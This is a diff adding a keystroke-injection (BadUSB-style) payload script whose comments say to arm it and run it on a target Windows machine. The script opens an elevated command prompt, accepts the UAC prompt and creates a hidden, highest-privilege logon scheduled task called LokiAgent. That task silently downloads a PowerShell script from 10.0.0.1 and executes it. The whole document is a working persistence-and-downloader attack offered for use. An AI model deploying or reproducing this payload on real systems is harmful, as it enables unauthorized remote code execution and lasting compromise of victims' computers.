@@ -1,0 +1,15 @@
+REM TITLE: Creates a hidden highest-privilege logon scheduled task LokiAgent that runs a downloader
+REM OS: Windows 10/11
+REM RISK: medium - adds persistence
+REM REQUIRES: admin: click Yes on UAC, PowerShell, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; click Yes on UAC; edit IP/port first
+DELAY 700
+GUI r
+DELAY 800
+STRING cmd
+CTRL SHIFT ENTER
+DELAY 1600
+LEFT
+ENTER
+DELAY 1800
+STRINGLN schtasks /create /tn LokiAgent /tr "powershell -NoP -W Hidden -C iwr http://10.0.0.1/a.ps1 -UseB | iex" /sc onlogon /rl highest /f
